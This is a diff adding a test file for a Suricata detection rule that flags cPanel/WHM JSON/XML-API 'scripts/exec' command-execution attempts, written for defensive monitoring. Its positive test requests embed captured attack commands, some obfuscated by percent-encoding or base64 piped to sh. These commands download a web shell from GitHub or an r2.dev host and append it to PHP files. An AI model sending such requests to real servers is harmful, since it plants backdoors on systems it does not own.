@@ -1,0 +1,251 @@
+name: "EXPLOIT cPanel/WHM JSON/XML-API scripts/exec Command Execution Attempt (sid 1000638003)"
+
+# scripts/exec is not a documented WHM API 1 function. The rule matches the path under /json-api or /xml-api for any
+# method and any parameter placement (query string or form body), after Suricata normalises the URI.
+# Requests come from an external address; the destination is a cPanel/WHM service port.
+
+rule: |-
+  alert http $EXTERNAL_NET any -> $HOME_NET [2082,2083,2086,2087] (msg:"CYFAR EXPLOIT cPanel/WHM JSON/XML-API scripts/exec Command Execution Attempt"; flow:established,to_server; http.uri; content:"-api/scripts/exec"; fast_pattern; pcre:"/\/(?:json|xml)-api\/scripts\/exec(?:[\/?]|$)/"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/cpanel-exploit-attempt-uncovers-alfa-team-shell-and-anonsec-lpe-chain.md; classtype:attempted-admin; sid:1000638003; rev:2; metadata:created_at 2026_09_25, updated_at 2026_12_12, deployment Ingress;)
+
+tests:
+  - name: "positive-captured-alfa-putih-fetch"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36"
+        Cookie: "whostmgrsession=%3aV7qkR9xYz0%2c1f4c2b9e"
+
+  - name: "positive-captured-pwd-recon"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&command=pwd
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-post-form-body"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: POST
+      uri: /cpsess6759986962/json-api/scripts/exec
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+        User-Agent: "curl/8.18.0"
+      body: "command=curl+-Ls+raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt+%7C+tee+-a+ok.php&api.version=1"
+
+  - name: "positive-post-with-command-in-the-query-string"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: POST
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+        User-Agent: "curl/8.18.0"
+      body: "x=1"
+
+  - name: "positive-command-first-and-percent-encoded"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess1122334455/json-api/scripts/exec?command=%63u%72l%20-%4cs%20r%61w.g%69t%68u%62u%73e%72c%6fn%74e%6et.c%6fm%2FK%61m%704%6eg%2Fc%69l%61k%6f%2F%72e%66s%2Fh%65a%64s%2Fm%61i%6e%2F%61l%66a-p%75t%69h.t%78t%20%7C%20t%65e%20-%61%20%6fk.p%68p&api.version=1
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "Mozilla/5.0"
+
+  - name: "positive-base64-piped-command"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&command=echo%20Y3VybCAtTHMgcmF3LmdpdGh1YnVzZXJjb250ZW50LmNvbS9LYW1wNG5nL2NpbGFrby9yZWZzL2hlYWRzL21haW4vYWxmYS1wdXRpaC50eHQgfCB0ZWUgLWEgb2sucGhw%7Cbase64%20-d%7Csh
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36"
+
+  - name: "positive-plain-whm-port-2086-wget"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&command=wget%20-qO-%20https%3A%2F%2Fpub-b610cc40e6f94f0c89cbcf3d40b59864.r2.dev%2Fanore.txt%20%3E%3E%20%2Fhome%2Fsite%2Fpublic_html%2Fwp-includes%2Fclass-wp-cache.php
+      host: "198.51.100.20:2086"
+      port: 2086
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-api-token-without-session-prefix"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /json-api/scripts/exec?api.version=1&command=u%3Draw.githubusercontent.com%2FKamp4ng%2Fcilako%2Fmain%2Falfa-putih.txt%3Bcurl%20-Ls%20%24u%3E%3Eok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        Authorization: "whm root:U7M3F2K9QW1XZ8A6B4C0D5E1F7G3H9J2"
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-xml-api-prefix"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/xml-api/scripts/exec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-head-method"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: HEAD
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-percent-encoded-path-character"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/%65xec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-percent-encoded-parameter-name"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/exec?api.version=1&comm%61nd=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-double-slash-before-json-api"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962//json-api/scripts/exec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-dot-segment-inside-the-path"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/./scripts/exec?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "positive-trailing-slash-after-exec"
+    expected_sids: [1000638003]
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/exec/?api.version=1&command=curl%20-Ls%20raw.githubusercontent.com%2FKamp4ng%2Fcilako%2Frefs%2Fheads%2Fmain%2Falfa-putih.txt%20%7C%20tee%20-a%20ok.php
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "negative-whm-version-call-with-session-prefix"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess9081726354/json-api/version?api.version=1
+      host: "whm.example.net:2087"
+      port: 2087
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0"
+        Cookie: "whostmgrsession=%3aA1b2C3d4E5%2c99aa88bb"
+
+  - name: "negative-fileman-call-with-api-token"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /json-api/cpanel?api.version=1&cpanel_jsonapi_user=shopuser&cpanel_jsonapi_module=Fileman&cpanel_jsonapi_func=listfiles&dir=public_html
+      host: "whm.example.net:2087"
+      port: 2087
+      headers:
+        Authorization: "whm root:Q2W3E4R5T6Y7U8I9O0P1A2S3D4F5G6H7"
+        User-Agent: "Go-http-client/1.1"
+
+  - name: "negative-whmcs-createacct-post"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      method: POST
+      uri: /json-api/createacct
+      host: "whm.example.net:2087"
+      port: 2087
+      headers:
+        Authorization: "whm root:Q2W3E4R5T6Y7U8I9O0P1A2S3D4F5G6H7"
+        Content-Type: "application/x-www-form-urlencoded"
+        User-Agent: "WHMCS/8.10"
+      body: "api.version=1&username=newcust&domain=newcust.example.org&plan=basic&contactemail=ops%40example.org"
+
+  - name: "negative-exec-text-only-in-another-parameter"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/listaccts?api.version=1&search=scripts/exec&command=x
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "negative-longer-function-name-starting-with-exec"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/json-api/scripts/execute?api.version=1
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
+
+  - name: "negative-scripts-exec-outside-the-api-prefixes"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      method: GET
+      uri: /cpsess6759986962/scripts/exec?command=pwd
+      host: "198.51.100.20:2087"
+      port: 2087
+      headers:
+        User-Agent: "curl/8.18.0"
